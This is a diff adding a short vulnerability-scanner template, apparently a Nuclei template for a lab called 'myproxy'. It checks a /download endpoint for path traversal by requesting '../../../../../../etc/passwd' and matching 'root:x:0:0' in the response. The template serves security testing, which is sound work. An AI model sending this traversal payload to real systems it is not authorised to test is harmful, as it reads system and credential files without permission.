@@ -1,0 +1,18 @@
+id: myproxy-lab-traversal
+info:
+  name: myproxy Lab — Path Traversal File Read on /download
+  author: myproxy
+  severity: high
+  description: Lab template — /download reads arbitrary files via traversal.
+  tags: myproxy-lab,traversal
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/download?file=../../../../../../etc/passwd"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["root:x:0:0"]
+        part: body
